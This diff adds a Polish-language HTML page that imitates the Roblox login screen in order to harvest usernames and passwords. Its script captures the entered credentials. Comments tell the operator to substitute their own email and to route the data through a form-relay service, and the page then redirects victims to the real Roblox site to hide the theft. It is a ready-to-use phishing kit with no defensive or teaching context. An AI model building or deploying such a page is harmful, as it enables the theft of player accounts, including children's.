@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Logowanie - Roblox</title>
+    <style>
+        body {
+            background-color: #232527;
+            color: white;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-container {
+            background-color: #ffffff;
+            padding: 40px;
+            border-radius: 10px;
+            width: 320px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            text-align: center;
+            color: black;
+        }
+        h2 {
+            margin-bottom: 20px;
+            font-weight: bold;
+        }
+        input[type="text"], input[type="password"] {
+            width: 90%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #aebfc2;
+            border-radius: 5px;
+            background-color: #f2f4f5;
+            font-size: 16px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00b06f;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            font-size: 18px;
+            cursor: pointer;
+            margin-top: 10px;
+            font-weight: bold;
+        }
+        button:hover {
+            background-color: #009a60;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #666;
+        }
+        .logo {
+            font-size: 24px;
+            font-weight: 900;
+            margin-bottom: 15px;
+            letter-spacing: 1px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-container">
+    <div class="logo">ROBLOX</div>
+    <h2>Zaloguj się</h2>
+    <form id="robloxForm">
+        <input type="text" id="username" placeholder="Nazwa użytkownika lub e-mail" required>
+        <input type="password" id="password" placeholder="Hasło" required>
+        <button type="submit">Zaloguj się</button>
+    </form>
+    <div class="footer">
+        Nie pamiętasz hasła? <a href="#" style="color:#007bb5;">Spróbuj odzyskać</a>
+    </div>
+</div>
+
+<script>
+    document.getElementById('robloxForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        var user = document.getElementById('username').value;
+        var pass = document.getElementById('password').value;
+
+        // Tutaj możesz zmienić adres email na swój
+        var myEmail = "TWÓJ_EMAIL@EXAMPLE.COM"; 
+        
+        // Opcja 1: Wyślij dane mailem (działa jeśli masz skonfigurowany backend, tutaj symulacja)
+        alert("Dane wysłane! \nUżytkownik: " + user + "\nHasło: " + pass);
+        
+        // Jeśli chcesz, aby dane leciały na Twój mail automatycznie bez JS backendu, 
+        // użyj usługi typu formspree.io. Wtedy action formularza powinno być:
+        // action="https://formspree.io/f/TWOJ_KOD" method="POST"
+        
+        // Symulacja ładowania jak na prawdziwej stronie:
+        var btn = document.querySelector('button');
+        btn.innerHTML = "Logowanie...";
+        setTimeout(function() {
+            window.location.href = "https://www.roblox.com/"; // Przekierowanie na stronę logowania po wpisaniu danych
+        }, 1000);
+    });
+</script>
+
+</body>
+</html>
